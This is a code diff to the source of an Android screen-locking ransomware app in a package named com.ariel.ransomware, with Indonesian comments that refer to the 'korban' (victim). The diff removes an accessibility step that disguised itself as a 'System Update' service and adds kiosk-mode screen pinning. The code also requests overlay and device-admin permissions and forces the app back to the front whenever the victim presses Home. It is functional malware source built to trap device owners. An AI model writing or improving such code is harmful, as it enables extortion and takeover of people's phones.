@@ -1,6 +1,7 @@
 package com.ariel.ransomware;
 
 import android.app.Activity;
+import android.app.ActivityManager;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
@@ -38,7 +39,7 @@ public class MainActivity extends Activity {
         dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         adminComponent = new ComponentName(this, DeviceAdmin.class);
 
-        // 1. Minta Izin Overlay
+        // Minta izin Overlay (Biar ga bisa di notif)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             if (!Settings.canDrawOverlays(this)) {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
@@ -48,18 +49,20 @@ public class MainActivity extends Activity {
             }
         }
 
-        // 2. Minta Izin Device Admin
+        // Minta izin Device Admin
         if (!dpm.isAdminActive(adminComponent)) {
             Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
             intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
             startActivity(intent);
         }
 
-        // 3. Minta Izin Aksesibilitas (WAJIB BIAR GA BISA DI CLOSE)
-        if (!isAccessibilityServiceEnabled()) {
-            Intent intent = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
-            startActivity(intent);
-            Toast.makeText(this, "Aktifkan System Update di Aksesibilitas!", Toast.LENGTH_LONG).show();
+        // Minta izin Pinning (Screen Pinning)
+        ActivityManager am = (ActivityManager) getSystemService(Context.ACTIVITY_SERVICE);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
+            if (!am.isInLockTaskMode()) {
+                // Mulai mode kiosk
+                startLockTask();
+            }
         }
 
         webView = new WebView(this);
@@ -73,11 +76,6 @@ public class MainActivity extends Activity {
         setContentView(webView);
     }
 
-    private boolean isAccessibilityServiceEnabled() {
-        String prefString = Settings.Secure.getString(getContentResolver(), Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
-        return prefString != null && prefString.contains(getPackageName() + "/" + LockService.class.getName());
-    }
-
     public class DeviceInfo {
         @JavascriptInterface public String getBrand() { return Build.BRAND; }
         @JavascriptInterface public String getModel() { return Build.MODEL; }
@@ -87,6 +85,10 @@ public class MainActivity extends Activity {
         public void unlockAndWipe() {
             runOnUiThread(() -> {
                 try {
+                    // Lepas lock task sebelum uninstall
+                    if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
+                        stopLockTask();
+                    }
                     stopService(new Intent(MainActivity.this, OverlayService.class));
                     
                     if (dpm.isAdminActive(adminComponent)) {
@@ -116,7 +118,7 @@ public class MainActivity extends Activity {
     @Override
     protected void onPause() {
         super.onPause();
-        // Kalau korban nekan Home, paksa balik ke depan
+        // Trik kalau korban kabur
         Intent intent = new Intent(this, MainActivity.class);
         intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
         startActivity(intent);
